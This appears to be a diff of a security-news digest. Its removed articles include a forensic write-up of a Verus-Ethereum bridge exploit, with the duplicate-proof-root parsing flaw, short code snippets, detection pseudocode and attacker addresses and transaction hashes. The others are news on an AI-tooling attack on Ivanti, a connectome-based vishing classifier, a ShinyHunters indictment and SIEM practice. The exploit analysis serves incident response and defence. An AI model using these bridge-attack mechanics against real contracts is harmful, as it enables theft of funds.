-
-The public Verus code reads proof root entries into a vector, then inserts them into a std::map using the system ID as the key. When the same key is already present, a plain map insert() does not overwrite the earlier value, meaning that a later duplicate Verus entry does not replace the root that was inserted first but rather is inserted after it.
-
-proofRoots.insert(std::make_pair( oneRoot.systemID, oneRoot ));
-
-The public Ethereum Solidity notarization parser follows a different pattern. It loops over the proof roots and updates stateRoot whenever it encounters the Verus system ID. If the array contains more than one matching entry, a later match can replace the value selected earlier.
-
-if (systemID == VERUS) { stateRoot = tempStateRoot; }
-
-This difference in data interpretation means that Verus can retain the first matching root value, while Solidity can end up with the last matching value.
-
-The same signed bytes producing different trusted roots
-
-One practical solution to this problem lies in critical identifiers having one accepted representation. If the protocol expects a single root for a system, repeated IDs should be rejected rather than silently resolved in different ways.
-
-The second failure: fabricated proof on the source side
-
-A malicious state root explains how the attacker made fabricated proof data acceptable to Ethereum. But before releasing tokens, a bridge must verify that this exact transfer was actually authorized and backed by value on the source chain.
-
-There are multiple transfer consistency checks in the public VerusProof contract code. One check compares the hash of submitted transfers in the destination system with the transfer hash recorded in the supplied export object. Other checks compare the expected source and destination system IDs. The goal of these checks is to confirm that the underlying source-side transaction really created the right obligation. These checks are shown below. Passing these checks establishes consistency between the supplied data and the expected system identifiers, but does not independently establish economic backing on the source chain.
-
-hashedTransfers == hashReserveTransfers systemSourceID == VERUS destSystemID == VETH
-
-The fabricated transfer was reported as having passed the relevant verification, although the payout was not supported by the real exported amount. Backward Labs published a proof-of-concept confirming a failure to verify the complete transfer lifecycle on the Verus side, including origin, transfer identity, count, and backing value. There is also reportedly no check of whether the included object is a genuine bridge export that authorizes the requested amount.
-
-In essence, we can describe the attack as a two-layer failure model, shown below.
-
-Two-layer failure model
-
-The May incident
-
-Notably, the Verus-Ethereum bridge had already experienced a major incident in May 2026. It was reported to involve a mismatch between the value associated with the source-side input and the much larger Ethereum-side payout, with a reported loss of roughly $11.58 million. The July incident was not identical: the public reconstruction adds a specific parser disagreement around duplicate proof roots.
-
-After the May incident, Verus released v1.2.17 on 3 July 2026. Its release notes described a hardened transaction proof meant to make it easier for the Ethereum contract to distinguish a genuine validated Verus export from other Verus data that merely looked like an export. However practical, this fix did not guarantee that every possible input shape or accounting relationship was safe.
-
-In other words, the scope of this fix was insufficient and only corrected one exploited path. The vulnerable mechanics remained: payouts could exceed the value independently proven to support them, and signed messages could have two different accepted proof roots.
-
-Reconstructing the incident as a DFIR case
-
-When investigating a typical smart contract theft, the most straightforward approach would be to open the exploit transaction, track transfers, and identify where the proceeds went. As useful as that may be, it only describes the outcome, while the central forensic questions still stand: what exact bytes caused Ethereum to trust the wrong state root, and what checks allowed that root to authorize the payout?
-
-A reliable reconstruction should start by collecting evidence from the Verus side and from the Ethereum side separately. Connecting them too early creates a risk of interpreting one chain entirely through what happened on the other. Below is a step-by-step reconstruction plan designed to collect comprehensive forensic information for incident response teams.
-
-Start with the Verus-side objects
-
-Preserve the complete serialized notarizations, not just the fields shown by a blockchain explorer. The explorer may display data that has already been decoded and normalized by the underlying implementation. If that implementation ignores duplicate entries, those entries may not appear in the displayed representation, which is exactly what happened in this case. The Verus explorer displayed the legitimate roots while the additional malicious entries were present in the serialized notarization. Record every proof root entry in original order, including repeated system identifiers, together with block context, notarization references, signature evidence, and the relevant source transactions. Determine which root the Verus implementation would select from those same bytes, then inspect the small export request and batch export to identify which details were genuine.
-
-Reconstruct the Ethereum trust changes
-
-Pull the raw calldata and receipts for both setLatestData() transactions. Inspect the bridge’s stored trusted root before and after each call, then compare the selected value against all root entries in the signed Verus message. This step connects the code-level disagreement to an actual change in the destination chain’s trusted state.
-
-For the final exploit transaction, retain calldata, execution trace, storage changes, token transfer logs, and internal value movement. Tracing the call reveals the route from import validation to reserve movement.
-
-Check the money separately
-
-Build a ledger of what the claimed source export could legitimately authorize. Include the asset identifier, amount, fees, conversions, destination recipient, and whether the same source export has already been used. Compare this independent result with the actual Ethereum payout, asset by asset.
-
-Keep off-chain evidence before it disappears
-
-Blockchain history is persistent, but relayer and notary process logs are not. Collect Bridgekeeper logs, node and RPC records, deployment histories, release versions, infrastructure and blockchain/smart contract monitoring alerts, and relevant infrastructure audit logs as soon as possible. The exact deployed bytecode and compiler settings also matter when deciding whether source code truly reflects the implementation running at the incident block. These evidence-handling steps are investigative recommendations, not a claim that we obtained access to private logs or affected infrastructure in this case.
-
-Detection opportunities before funds leave the bridge
-
-The strongest security signals in this case were the unusual changes in the objects the bridge was about to trust, introduced in the attacker’s setup. Those changes can flag suspicious activity long before the final reserve transfer and can be used in prevention and detection rules.
-
-1. Duplicate proof root IDs
-
-A notarization should not contain two critical entries for the same system ID when the protocol expects a single root. This can be treated as a high-confidence failure. Reject or quarantine the message before it can update trusted state.
-
-2. Different decoder results
-
-Decode the exact same serialized object using a Verus-compatible implementation, an Ethereum-compatible implementation, and ideally a small independent reference parser. Compare the system ID, selected root, block height, amount, asset identity, and any field used in authorization. If a mismatch is detected, immediately stop further processing. Do not share the same parsing logic between the primary verifier and the independent check, or both may repeat the same bug.
-
-3. Chain state mismatch
-
-Before accepting a new root via a state update call, compare it with a root independently derived from the expected source-chain checkpoint. A root that matches the signed bytes but disagrees with canonical source state deserves immediate investigation.
-
-4. Value discrepancy
-
-A monitoring service should calculate expected backing from source events, then compare it with the release requested on Ethereum. This includes token identity, decimal conversion, fees, and previous claims. A tiny export followed by a multi-million-dollar payout is an obvious alarm, but the more durable rule is to reject any unexplained difference rather than depend only on a large ratio. In essence, the monitoring rule should implement the following logic:
-
-authorized_release = verified_source_value + allowed_adjustments if requested_destination_release > authorized_release: reject_import_and_alert()
-
-For real use cases, this implementation should be complemented with per-asset accounting, calculations with exact integer units, fee handling, replay protection, and an explicit definition of allowed adjustments.
-
-An independent monitor can compare source state, parsing results, and destination value before assets are released. Below is a monitoring model that builds on all the aspects we described earlier.
-
-Independent bridge monitoring and circuit breaker architecture
-
-Note that when a release is unusually large or affects multiple reserve assets, a rate limit or circuit breaker can create time for additional validation. These controls cannot correct a faulty parser, but they can limit the damage of a single implementation error.
-
-Another approach to testing
-
-Ordinary unit tests may show that each parser works on normal notarizations while still missing the problem that mattered in this incident. The interesting test is to give two implementations an input which is valid enough to parse but which contains discrepancies that expose different interpretations.
-
-A differential test harness can generate and mutate serialized notarizations, feed the exact same bytes to every implementation, and compare the results. Useful cases include repeated system IDs, changed entry order, unusual vector lengths, alternative integer encodings, unknown optional fields, trailing bytes, and boundary values. The focus of such testing is whether two parsers both accept an object but disagree about the interpretation of a critical field.
-
-input_bytes -> Verus-compatible decoder -> result_A -> Solidity-compatible decoder -> result_B -> independent reference model -> result_C if result_A != result_B or result_B != result_C: fail_test()
-
-The same testing idea applies to accounting. Generate genuine source exports across asset types and conversions. Confirm that the destination obligations are exactly the ones implied by those exports, and that replays, wrong currency IDs, altered recipient fields, or unexpected counts cannot create a new payout. Researchers have publicly proposed this as follow-on validation to ensure the legitimacy of transfers.
-
-Conclusion
-
-The July 2026 Verus-Ethereum exploit serves as an example of how a valid signature check might not be enough to ensure transfer consistency. The same authenticated message could lead to two different roots, depending on which side reads it. Once Ethereum accepted the attacker’s preferred root, the import checks did not provide enough independent assurance that the claimed payout was backed by a legitimate source-chain export.
-
-The practical takeaway is that a cross-chain bridge has to agree on the meaning of signed data, verify the origin of the claimed transfer, and check the value before releasing reserves. If one of those steps depends entirely on another implementation making the right assumption, the trust boundary must be considered incomplete. A valid signature only confirms who signed the message and does not indicate the message’s meaning. The bridge has to rely on separate mechanisms to validate its interpretation.
-
-Indicators of compromise
-
-Indicator
-
-Artifact
-
-0xa1f1e65c1cea4dba4ae439cd4dcdba6cc2dbda0ed1228e61f29ae9c9324eb099
-
-Ethereum exploit transaction
-
-0xBda71b58cEc0b1C20A8f87cCD52FA0679747855c
-
-Ethereum attacker address
-
-0xCFd0A20703cD11E0b9f665e1C3F1Ef989C142D54
-
-Ethereum profit address
-
-0x71518580f36FeCEFfE0721F06bA4703218cD7F63
-
-Bridge contract
-
-0x54e03a1682fd0bb065b669f6296f97028dcfd4ce
-
-VerusProof contract
-
-0x8f21bd8f0fce72ac959caa93a9923d85f902dfc6eddac2785ac5bc49c3b28d8f
-
-First Ethereum state update
-
-0x51b1c8341da4092b7d1e0e4865f7b318de4e96245358b05b2bff2df50adaf0c9
-
-Second Ethereum state update
-
-5b5043febfd7f7c089e976d11d0f87a904881266bb96dd118b3d69b0e02aab52
-
-Verus export request
-
-e26e270d33543520abf4948980edbe62adf85564e512f43cc6da0808ca4e09a6
-
 ### [Ivanti Takes ITSM Service Offline After ARTEX Attack](https://www.infosecurity-magazine.com/news/ivanti-takes-itsm-service-offline/)
 2026-12-23 · Infosecurity Magazine
 Evidence: press · single source · full text
@@ -12744,7 +12206,7 @@ The Harder You Try, The Harder You Fail: The KeyTrap Denial-of-Service Algorithm
 Downgrading DNSSEC: How to Exploit Crypto Agility for Hijacking Signed Zones – USENIX Security 2023
 
 ### [Introducing Autonomous WAF: The attack is in the pattern](https://blog.cloudflare.com/autonomous-waf/)
-2026-12-22 · Cloudflare Blog · Cloudflare
+2026-12-22 · Cloudflare Security · Cloudflare
 Evidence: first-party · single source · full text
 
 > Today, we are announcing Autonomous WAF, a new capability of Cloudflare WAF that analyzes a zone's traffic over time to identify anomalies, stateful attacks, and agentic...
@@ -13086,7 +12548,7 @@ hxxps://kopiaiagent[.]com/kp/v1/provision
 hxxps://github[.]com/LINYIQ66/kopi-agent
 
 ### [Lessons from the front lines: Defending against AI-powered cyber attacks](https://blog.cloudflare.com/defending-against-ai-powered-cyber-attacks/)
-2026-12-22 · Cloudflare Blog · Cloudflare
+2026-12-22 · Cloudflare Security · Cloudflare
 Evidence: first-party · single source · full text
 
 > Another critical aspect to securing infrastructure from AI threats is ensuring all production and non-production domains are protected from web application, denial-of-service...
@@ -14023,14 +13485,6 @@ Malwarebytes Scam Guard helps you analyze suspicious links, texts, and screensho
 
 Available with Malwarebytes Premium Security for all your devices, and in the Malwarebytes app for iOS and Android.
 
-### [Ivanti down and out: Pulls IT service management cloud offline after AI-powered attack](https://www.theregister.com/security/2026/12/22/ivanti-down-and-out-pulls-it-service-management-cloud-offline-after-ai-powered-attack/5318108)
-2026-12-22 · The Register Security
-Evidence: press · single source · full text
-
-> "At this time, we do not believe that there is a Zero-day vulnerability being used in these attacks
-
-Corporate IT helpdesks and hubs are feeling the pain after Ivanti pulled its entire cloud-hosted IT Service Management (ITSM) platform offline in the wake of an AI-powered attack that handed hackers the credentials to customers' IT environments. The enterprise software slinger said in a security advisory that it first spotted suspicious activity in one of its cloud environments on December 17. By December 20, it was observing suspicious logins across additional environments, initially originating from Hong Kong, mainland China, and Singapore, prompting it to suspend all ITSM cloud services. "This has been an automated attack originating from AI tooling, including at least ARTEX, that has abused legitimate functionality," Ivanti said. "At this time, we do not believe that there is a Zero-day vulnerability being used in these attacks." Ivanti said the attackers accessed a database containing credentials customers had entrusted to its ITSM platform and that it has since received reports that those credentials were used for nefarious purposes in a limited number of customers' environments. The vendor said it is aware of a "handful" of customers whose data may have been compromised and had contacted those affected, though it stopped short of providing a precise figure. Microsoft said it has been tracking a campaign targeting Ivanti-related service principals and application integrations in customers' Entra ID tenants since December 19. The Windows maker has assigned the attackers the moniker Storm-3429. The miscreants have used compromised application credentials to access Microsoft Graph, conduct reconnaissance, search mailboxes, and establish persistent access to customers' environments. "We assess that the threat actor used an agentic offensive framework (AOF) to automate the activity," Microsoft's threat intelligence team said. "This highlights how attackers can combine compromised application credentials with AI-enabled tooling to accelerate reconnaissance and access to organizational resources without requiring interactive user sign-ins." Depending on the permissions customers granted their Ivanti integrations, the stolen credentials could give attackers access to connected mailboxes as well as directory and device data held in Microsoft's Entra ID and Intune. Ivanti wants customers to change any credentials and secrets that may have been exposed without waiting for ITSM to come back online. The vendor recommends starting with those used to access email and collaboration tools and identity management systems. Microsoft says customers should also check for rogue credentials added to applications and look for unusual service principal sign-ins. For customers wondering when they'll be able to get back to dealing with their IT tickets, Ivanti has little in the way of good news. The vendor has yet to provide an estimated time for service restoration and says the nature of the ARTEX attack ruled out switching customers over to its disaster recovery infrastructure. Customers hoping to get their hands on a backup or an export of outstanding support tickets to keep their service desks ticking over in the meantime are similarly out of luck. "All Ivanti resources are prioritizing containment and recovery actions," the vendor said. While Ivanti says its ITSM cloud infrastructure and codebase are separate from those underpinning its other products, its efforts to contain the attack are causing disruption elsewhere in its portfolio. Geographic IP restrictions imposed by the vendor mean Ivanti Neurons agents in Singapore, Beijing, Hong Kong, and Shanghai may also find themselves locked out. Ivanti has also advised customers running on-premises versions of its ITSM software to disable anonymous user functionality as a precaution. As of Tuesday morning, Ivanti's cloud status page continues to list the incident as unresolved. ®
-
 ### [Australia’s Cyber Incidents: Lessons in Exposure Management and Risk Reduction](https://blog.qualys.com/qualys-insights/2026/12/22/australia-december-2026-cyber-incidents-nemesiis)
 2026-12-22 · Qualys Blog · Qualys
 Evidence: first-party · 36 sources · full text
@@ -14699,156 +14153,6 @@ At the end of the day, our team is responsible for what we ship and how it affec
 
 According to CNET. Read their review →
 
-### [How I taught a fly to detect vishing emails](https://securelist.com/fruit-fly-connectome-versus-vishing-emails/122441/)
-2026-12-22 · Securelist (Kaspersky) · Kaspersky
-Evidence: first-party · single source · full text
-
-> Instead of thousands of features, as with TF-IDF, we get only 192 (96*2)
-
-Introduction
-
-In September 2026, Google Research published a report presenting the outcome of nearly a decade of work: the complete connectome of the Drosophila fruit fly. A connectome is a comprehensive map of neural connections that describes the number of neurons and synapses, as well as the structure of this network. It’s essentially a wiring diagram of the brain, but it doesn’t describe neuron physiology or modulation, so the study shouldn’t be treated as a manual on how a fly’s brain works. Even so, it didn’t take long before the fruit fly was taught to play DOOM and Super Mario 64, and even to bet on the stock market. As a spam analysis expert, I was primarily interested in whether a fruit fly’s brain could help categorize email threats. I’ll skip ahead and answer that question right away: yes, it can, but with certain caveats. In this post, I’ll explain how I used a fly’s connectome to detect vishing, and why this isn’t the most effective way to protect email.
-
-Fly vs. toad
-
-To run an experiment like this, we first need to define a dataset. One of the fruit fly’s predators in the food chain is the toad. So I decided to train the Drosophila connectome on TOAD attacks. TOAD (telephone-oriented attack delivery) combines social engineering and phishing techniques, where cybercriminals use various communication channels to get the victim to make a phone call. Let’s look at an email attack as an example. The attacker sends the victim an email that’s styled as a notification from some service and contains a phone number. The user is asked to call this number to resolve an issue: claim a refund, cancel an order, renew a subscription, or the like. During the call, the attacker may trick the victim into giving away their bank card details or persuade them to install software on their device that turns out to be malicious. TOAD attacks are a form of vishing that often relies on mass phishing emails as its delivery vector, which means samples regularly end up in our spam traps. As a result, we’ve collected a corpus large enough to build a dataset.
-
-Sample TOAD email
-
-Training
-
-Essentially, a connectome can be viewed as a recurrent neural network (RNN), which means that the experiment in training a fly’s brain can be treated as a machine learning task. RNNs are often trained using standard backpropagation through time (BPTT). This approach updates the RNN’s preset parameters, including weights, to adjust its computations. However, implementing this algorithm for a small experiment would be too costly and time-consuming, so I decided to try reservoir computing instead. With this approach, the network, that is, the Drosophila connectome, remains fixed, and only one of its components is trained: the readout layer.
-
-A simple example can show the advantage of this approach. Imagine we’re standing by a small pond and throwing stones into it. When a stone hits the water, waves spread across the surface of the pond. The heavier the stone, the bigger the wave. We throw the stones in a certain rhythm, so the waves overlap and form a pattern. Let’s place several water level sensors around the edges of the pond and give the whole system a logical rule: if a sensor reading is above a certain threshold, the stones are being thrown frequently. So, we know nothing about the pond itself, but we’ve learned to read its state from the movement of the waves. Returning to our experiment, let’s map these concepts: the pond in this example is the network of connectome neurons, the stones are words from emails, the waves are the state of the network, the sensors are readout neurons (more on them later), and the rule is logistic regression. When we train an entire RNN, we dig up the pond again every time: we know its size, shape, and depth, and we put up barriers so that the waves spread the way we need them to. As already mentioned, this approach is quite complex and time-consuming, so to save resources, I decided to train only a part of the system rather than all of it, and reservoir computing was perfect for this. Time to assemble the dataset, code the decision logic, and run the model!
-
-ML model
-
-The Drosophila connectome consists of 166,691 neurons. Of these, I used only the mushroom body, the structure in the fly’s brain that’s responsible for associative learning. It’s worth noting that the connectome itself doesn’t specify cell types. They’re listed in a separate annotation table in the FlyWire database, which contains descriptions of connectome elements and datasets of neurons and synapses. Using this table, I selected three classes of neurons:
-
-Name
-
-Count
-
-Description
-
-Kenyon cells
-
-5,177
-
-Sensory information processing cells; in our case, the primary input
-
-MBON
-
-96
-
-Mushroom body output neurons
-
-DAN
-
-331
-
-Dopaminergic neurons, the training signal
-
-The plan was simple: to replicate the fly’s actual learning circuit. It works as follows. First, olfactory information reaches the Kenyon cells (KCs) from the projection neurons (PNs) of the antennal lobe. These are the main relay neurons of the insect olfactory system, which pass information about odors to the mushroom body. Each KC collects input from a small random set of these neurons. A regulatory mechanism involving APL (anterior paired lateral) neurons then kicks in: it triggers global inhibition that leaves only a few percent of the cells active. The result is a sparse stimulus code, meaning only a small fraction of all neurons respond to each individual signal. During learning, dopaminergic neurons (DANs) modulate KC→MBON synapses, that is, change their strength. As a result, MBON activity comes to encode the valence of the stimulus, which influences whether the fly chooses to approach an object or avoid it. That’s how a fly learns.
-
-We replicated the architecture of this circuit using 5,604 neurons instead of 167,000. Information enters through the Kenyon cells: we input synthetic patterns that mimic signals from olfactory projection neurons. KCs transform input signals into a high-dimensional sparse code with many individual features that make it possible to tell stimuli apart. The output is read from the MBONs. However, the learning mechanism differs from the one described above: the synaptic weights remain fixed, and the network itself forms a reservoir where the computations are performed. Only the readout layer, which takes its data from the MBONs, is trained.
-
-Initial result
-
-To evaluate the model’s performance, we can define two key questions.
-
-The first question is a practical one: does a connectome-based classifier produce more accurate results than the classical approach? As a baseline for comparing the outputs, I used TF-IDF (term frequency–inverse document frequency) with logistic regression. TF-IDF is a statistical measure of how significant a particular word is relative to all words in a text.
-
-The second question is far more interesting: do we really need a fly’s brain, or is a random graph with the same characteristics enough to solve our task? To answer this question, I added a control model: the same network, but with the connection targets randomly shuffled. It retains all the parameters of the connectome-based model: the number of neurons and synapses, the weight distribution, and the share of inhibitory connections. The only change is what’s connected to what.
-
-Initial results were disappointing.
-
-Accuracy comparison of three models, first stage (download)
-
-The classifier’s accuracy didn’t even reach 0.7, while TF-IDF scored above 0.9. More interestingly still, the randomly rewired graph performed better than the connectome model.
-
-Now let’s compare the time it takes to check a single message: the connectome is hundreds of times slower than TF-IDF.
-
-Time needed to check one email, three models, ms, first stage (download)
-
-A dismal result. But is it really all that bad?
-
-What’s the problem?
-
-The first version of the model performed poorly for two reasons:
-
-Narrow MBON bottleneck. Instead of thousands of features, as with TF-IDF, we get only 192 (96*2). A fly doesn’t need any more than that: “danger or treat” can be encoded in a few bits, but text classification is a slightly more complex task.
-
-Long email texts. The reservoir has a fading memory: a word’s contribution decreases roughly geometrically with each subsequent word, and after 20 or 30 words, it becomes negligible in the overall score. For an email of several hundred words, this means that the final score reflects only the nature of the email’s ending, while averaging across the entire sequence blurs individual computations: for example, the beginning of the email can no longer be discerned.
-
-I solved the first problem by adding Kenyon cells to the readout layer. Previously, KCs were only responsible for the sparse representation of input data, but now they also help generate features for the classifier. This gave the model 10,546 features instead of 192 (5,177 KC*2 + 96 MBON*2), which significantly increased detection granularity. Another option was to increase the number of MBONs. However, by doing so, we would have strayed from the original goal of the experiment. Our model would then no longer resemble a real neural map of a fly, since the number of MBONs in the Drosophila connectome is limited.
-
-To solve the second problem, I added windows with mean and max aggregation. Let me explain the windowing approach in more detail.
-
-Solution: windows
-
-The reservoir reads the email text word by word, and we can calculate how its memory fades using the exponential moving average (EMA) formula. In our context, this is also the difference equation for a discrete-time leaky integrator:
-
-x(t) = (1−a) * x(t−1) + a * tanh(W·x(t−1) + W_in·u(t) + b)
-
-where a is the leak rate, t is the current step, and t–1 is the previous step. The tanh term is the state update equation of an RNN, in our case an echo state network (ESN), that is, a network with fixed weights. By repeatedly applying tanh at each step, the network performs a sequence of nonlinear transformations over time, accumulating the input history in its state.
-
-The typical range for the leak rate is approximately 0.1–0.5, so we can use the middle value of 0.3 for our calculations. Let’s take one neuron and use f(t) to denote what the input value dictates to it at step t (the tanh in the formula). For simplicity, we’ll count each word as one time step. This gives us the following formula:
-
-new state = 0.7 * old state + 0.3 * f(input value)
-
-Then the decay coefficient for the first word is calculated as follows:
-
-If f(1) = 1.0, then x(1) = 0.7 * 0 + 0.3 * 1.0 = 0.300
-
-For the second word:
-
-f(2) = 0.5; x(2) = 0.7 * 0.300 + 0.3 * 0.5 = 0.210 + 0.150 = 0.360
-
-For the third:
-
-f(3) = −0.8; x(3) = 0.7 * 0.360 + 0.3 * (−0.8) = 0.252 − 0.240 = 0.012
-
-For the fourth:
-
-f(4) = 0.0; x(4) = 0.7 * 0.012 + 0.3 * 0 = 0.008
-
-With each subsequent step, the first word’s contribution is multiplied by 0.7. The initial contribution of 0.300 drops to 0.210 (70% of the original) at the second step and to 0.147 (49%) at the third. By the twentieth word, it’s just 0.00034.
-
-The general form of the decay formula can be written as follows:
-
-x(t) = 0.3 * [ f(t) + 0.7*f(t−1) + 0.49*f(t−2) + 0.343*f(t−3) + … ]
-
-In a real check, we need to calculate two time steps per word, that is, multiply not by 0.7 but by 0.49 (0.7 * (0.7 * x) = 0.49 * x). After ten steps, the weight of the first word will already be less than 0.1% of the original, and after twenty, it’ll be negligible. By the end of the calculations, only the bottom of the email will carry any real weight – and that most likely contains a signature and other boilerplate. We could try the opposite and take only the beginning of the email. However, this approach won’t work either: that snippet would only capture a greeting like “Hello Dear How are you?”, which is irrelevant to the experiment.
-
-To solve this problem, I started using windows: I split the email into partially overlapping fragments and ran these windows through the reservoir separately. For small windows, decay isn’t critical: with this approach, the first word in a short segment still carries real weight.
-
-Each window outputs its own features (f(t)), which we then analyze using two metrics:
-
-Mean. If an email looks like business correspondence, the average score across all windows won’t raise any suspicion either. Because the text is divided into smaller parts, the mean value helps assess the overall character of the document.
-
-Maximum across windows. For each feature, we take its highest value across all windows. The maximum answers the question: “Is there at least one place in the email that raises suspicion?” If four windows are fragments of an email with text about paying for purchases, and the fifth says “call this number to cancel a $100,000 transaction”, the mean will smooth this out, but the maximum will preserve it.
-
-This way, we get twice as many results, which answer two different questions: “What’s the overall nature of the text?” and “Does it contain signs of vishing?”
-
-Final result
-
-After all the changes and experiments, it finally paid off: the model’s accuracy reached 0.94! That’s on par with the TF-IDF approach and better than the control model with shuffled “wiring”.
-
-Accuracy comparison of three models, second stageе (download)
-
-However, accuracy alone isn’t enough to judge how effective an algorithm is. The optimized model did start producing good results, but we should also consider criteria such as model training time and the time needed to check one email.
-
-Time needed to train three models, s, second stage (download)
-
-Time needed to check one email, three models, ms, second stage (download)
-
-Given the unconventional nature of our experiment, training time isn’t that critical and it can lag behind that of the traditional TF-IDF approach. Check time, however, is crucial when it comes to detecting TOAD attacks, and this is where our model underperforms. In practice, at a scale of hundreds of thousands of emails, a scanning speed orders of magnitude slower than modern methods falls short of what’s required for email threat detection. We could keep experimenting and fine-tuning the algorithm. But we’ve already achieved what we set out to do in this experiment. Given how difficult the model is to implement and the fact that it can’t be used in production, there’s little point in optimizing it further.
-
-Conclusion
-
-It’s easy to see why the fruit fly connectome got so much attention: it’s not every day that you get to run a computational model of a fly’s brain to play DOOM instead of chasing the fly around the kitchen with a dishcloth. But the results aren’t ready for production yet – specialized tasks still call for purpose-built methods. To protect against email-borne vishing lures, we recommend an effective email security solution like Kaspersky Security for Mail Server – instead of a fruit fly brain.
-
 ### [Where Cybercrime Scam Money Goes: From Fake Ads to Spy Ring](https://www.huntress.com/blog/declassified-apac-follow-the-money)
 2026-12-22 · Huntress Blog · Huntress
 Evidence: first-party · single source · full text
@@ -15268,14 +14572,6 @@ We’ll keep sharing what we learn about ARTEX and the broader agentic threat la
 *Qualifying customers can activate their trial through MCA-E, Enterprise Agreement, CSP, and Web Direct channels. The 30-day trial period begins when you set up Perception under the trial offer. If usage exceeds $6,000 USD during the 30-day trial period, the additional usage will be charged to your selected pay-as-you-go or AI Flex plan at the applicable rates. After the 30-day trial period ends, all additional usage will be charged to your selected plan at the applicable rates. Sign up requires security administrator access to the Microsoft Defender portal, and URBAC enabled.
 
 The post Meeting the pace of AI-powered attacks: New agentic defenses against ARTEX appeared first on Microsoft Security Blog.
-
-### [Two more alleged ShinyHunters named while accusations fly of murder-for-hire plot against ex-Google threat hunter](https://www.theregister.com/security/2026/12/22/two-more-alleged-shinyhunters-named-while-accusations-fly-of-murder-for-hire-plot-against-ex-google-threat-hunter/5318089)
-2026-12-22 · The Register Security
-Evidence: press · single source · full text
-
-> Van der Stap allegedly hired a thug named “Alex” to kill Austin Larsen, a prominent security researcher who tracked ShinyHunters and associated threat group The Com for Google’s...
-
-A US grand jury indictment unsealed on Monday names two alleged ShinyHunters members, 23-year-old Adel Zohair El Mainy and 27-year-old Rafael Lenoir. The two men, both French nationals, were arrested in France in 2025 and face prosecution. Also on Monday, another suspected ShinyHunter – one of the cybercrime gang’s alleged leaders, Pepijn van der Stap – appeared in a Dutch court where prosecutors reportedly named two intended victims of an alleged murder-for-hire plot that Van der Stap is accused of masterminding. Van der Stap allegedly hired a thug named “Alex” to kill Austin Larsen, a prominent security researcher who tracked ShinyHunters and associated threat group The Com for Google’s threat intelligence team. Wired first reported that Larsen was one of the two targeted individuals. The other alleged target was identified by Dutch news outlet RTL as “Adel E,” a French former member of ShinyHunters, who appears to be El Mainy. Larsen, who was first made aware of the murder plot against him in September, told The Register: “I am proud of my work tracking and disrupting cybercriminal groups and helping impacted organizations respond to their intrusions. Even after facing repeated threats and harassment from these groups over the years, the allegations in this case represent a serious escalation, and I am grateful to the FBI and Dutch authorities for their work.” Van der Stap, according to RTL, said the murder orders were “not meant to be taken seriously.” A ShinyHunters spokesperson previously told The Register, “we don't attack human beings.” According to the indictment, El Mainy and Lenoir were key members of ShinyHunters between 2020 and 2021, during which time they and other criminals victimized more than 60 companies in the US and abroad, stealing data and demanding ransom payments. In June 2023, the two men allegedly established BreachForums v2 as ShinyHunters’ primary data leak site and an online marketplace where other crooks could buy and sell stolen access credentials and hacking services. “El Mainy also profited by selling stolen data himself to forum members who reached out to him through the forum,” the court documents allege. “For example, in or about January 2024, El Mainy sold a database containing data that he had hacked from a telecommunications company that contained more than 70 million customer records, including the customers’ Social Security Numbers, dates of birth, and other PII to a member of BreachForums v2 for $10,000.” While the court documents don't name the victimized telecom firm, the date and 70 million customer record count match up with the massive AT&T breach, which has been attributed to ShinyHunters. By 2023, El Mainy had allegedly begun using the name ShinyHunters for his own cybercrime activities and extorting victim companies by demanding ransom payments in exchange for promising to destroy stolen data. In some cases, those promises were false, according to the court documents. “Not only did El Mainy lie to companies to obtain ransom payments, he also stole from other hackers by lying about the amount of ransom payments and keeping more than his agreed-upon share,” Acting US Attorney Neil Floyd for the Western District of Washington said in a statement, echoing allegations in the indictment. In one case, the crook allegedly demanded $300,000 to delete a foreign restaurant chain’s data. The victim paid him about $200,000, the court documents claim, adding that El Mainy did not delete the files. El Mainy apparently told his co-conspirators that he only received about $100,000 from the victim. After promising the other crims he would pay them 65 percent of the extortion money, he allegedly kept $135,000 of the payment instead of $70,000. El Mainy has been in French custody since his arrest in June 2025. Lenoir has been in French custody since his arrest in September 2025. If convicted in the US, the two men face lengthy sentences. The conspiracy charges carry a maximum penalty of 10 years in prison, and the conspiracy to commit wire fraud charge carries a maximum penalty of 27 years. Aggravated identity theft carries a mandatory penalty of two years in prison to run consecutively to any other sentence imposed, and wire fraud carries a maximum penalty of 20 years. In addition to El Mainy and Lenoir, at least three other alleged ShinyHunters members, including Van der Stap, have been arrested, and the FBI previously said law enforcement has arrested “multiple” suspects following the high-profile FBI hack in September. ®
 
 ### [How Zero Trust, MFA, Conditional Access and ITDR Stop Identity Attacks](https://www.sophos.com/en-us/blog/how-zero-trust-mfa-conditional-access-and-itdr-stop-identity-attacks)
 2026-12-22 · Sophos Blogs · Sophos
@@ -18011,318 +17307,6 @@ Recent corporate victims include New Balance, Rakuten Securities, power giant JE
 
 Jeffrey J Coleman / Shutterstock.com
 
-### [A structured approach to SIEM operations: from onboarding log sources to detecting incidents](https://securelist.com/structured-approach-to-siem-operations/122372/)
-2026-12-21 · Securelist (Kaspersky) · Secureworks
-Evidence: first-party · single source · full text
-
-> Detection logic: a set of conditions (events, sources, context) that reveal an active threat or suspicious activity
-
-Effective monitoring in a modern SOC isn’t possible without a SIEM. This system collects telemetry, correlates events to detect threats, and centralizes logs for investigations and regulatory compliance.
-
-However, the main challenge lies in the common misconception that a SIEM is a set-it-and-forget-it tool. How effective the system is depends directly on how well it’s adapted to a specific infrastructure. Because every IT environment is dynamic and heterogeneous, tuning and evolving a SIEM never stops, and you need to plan for this at the design stage. Buying licenses and onboarding sources is only the tip of the iceberg. The real challenge is keeping the system running and making it better.
-
-In this article, we share what Kaspersky has learned from running a SIEM and how to organize the work so the system delivers real value.
-
-A short glossary:
-
-Use case: a description of a threat, the reason to look for it, and the methods for detecting it (methodologies such as the MaGMa Use Case Framework are used to structure these scenarios). One use case can involve multiple detections.
-
-Detection logic: a set of conditions (events, sources, context) that reveal an active threat or suspicious activity.
-
-Correlation rule: a SIEM technical object that implements detection logic.
-
-Alert: an automated SIEM notification of a suspected security incident, triggered by a specific detection.
-
-Security incident: a confirmed violation of information security policies or requirements, verified during initial alert analysis.
-
-Defining the task
-
-Before moving on to practice, let’s list the tasks involved in operating this system. In an ideal world, a SIEM automates and supports the relevant operational processes of a SOC:
-
-Log management
-
-Use case management
-
-Security monitoring
-
-However, our experience assessing SOC maturity shows that these processes are often either missing or not sufficiently formalized. Global SOC-CMM research confirms this (SOC Maturity Report, page 13): in most developed markets (Europe, Asia, and the Middle East), maturity levels range from 2.0 to 2.4 on a five-point scale.
-
